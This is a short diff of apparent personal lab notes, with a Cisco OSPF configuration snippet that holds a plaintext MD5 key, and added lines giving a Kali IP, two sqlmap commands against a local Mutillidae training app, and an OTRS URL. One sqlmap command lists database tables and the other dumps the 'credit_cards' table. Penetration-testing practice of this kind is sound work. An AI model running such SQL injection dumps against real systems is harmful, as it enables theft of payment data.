@@ -73,6 +73,7 @@ configure terminal
 
 
 
+---------------------
 
 
 
@@ -83,3 +84,23 @@ ip ospf message-digest-key 1 md5 Welcome123
 shut
 no shut
 end
+
+--------------
+
+kali
+
+192.168.101.203
+
+
+
+sqlmap --url="https://127.0.0.1/mutillidae/src/index.php?page=user-info.php&username=admin&password=adminpass&user-info-php-submit-button=View+Account+Details" -D mutillidae -T credit_cards --dump
+
+
+
+sqlmap --url="https://127.0.0.1/mutillidae/src/index.php?page=user-info.php&username=admin&password=adminpass&user-info-php-submit-button=View+Account+Details" -D mutillidae --tables
+
+
+
+http://208.8.8.133/otrs/customer.pl
+
+-------
